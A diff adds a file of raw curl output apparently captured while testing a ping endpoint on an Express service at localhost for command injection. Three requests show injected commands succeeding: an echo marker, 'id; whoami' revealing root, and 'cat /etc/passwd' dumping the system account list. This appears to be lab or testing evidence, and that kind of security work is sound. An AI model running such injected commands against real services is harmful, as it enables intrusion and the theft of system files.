@@ -1,0 +1,49 @@
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    349 100    329 100     20   9547    580                              0100    349 100    329 100     20   9544    580                              0100    349 100    329 100     20   9543    580                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 329
+ETag: W/"149-WxptafG326fCam2TBvV3trZras8"
+Date: Mon, 07 Dec 2026 18:36:06 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.015 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.015/0.015/0.015/0.000 ms\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    398 100    360 100     38  22010   2323                              0100    398 100    360 100     38  21999   2322                              0100    398 100    360 100     38  21994   2321                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 360
+ETag: W/"168-Qat/8yWb8Oge0MFSKZNiBquiOL0"
+Date: Mon, 07 Dec 2026 18:36:10 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; echo INJETADO_OK","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.021 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.021/0.021/0.021/0.000 ms\nINJETADO_OK\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    419 100    387 100     32  31432   2599                              0100    419 100    387 100     32  31412   2597                              0100    419 100    387 100     32  31404   2596                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 387
+ETag: W/"183-WwJG9t+6SajbPrc8QemnufKjlxg"
+Date: Mon, 07 Dec 2026 18:36:13 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; id; whoami","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.016 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.016/0.016/0.016/0.000 ms\nuid=0(root) gid=0(root) groups=0(root)\nroot\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100   1280 100   1243 100     37 205.3k   6258                              0100   1280 100   1243 100     37 205.0k   6248                              0100   1280 100   1243 100     37 204.9k   6245                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 1243
+ETag: W/"4db-UXvkve9+SNdyXw/X8hl8iSoyNxg"
+Date: Mon, 07 Dec 2026 18:36:16 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; cat /etc/passwd","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.010 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.010/0.010/0.010/0.000 ms\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\n_apt:x:42:65534::/nonexistent:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/bash\n","stderr":""}
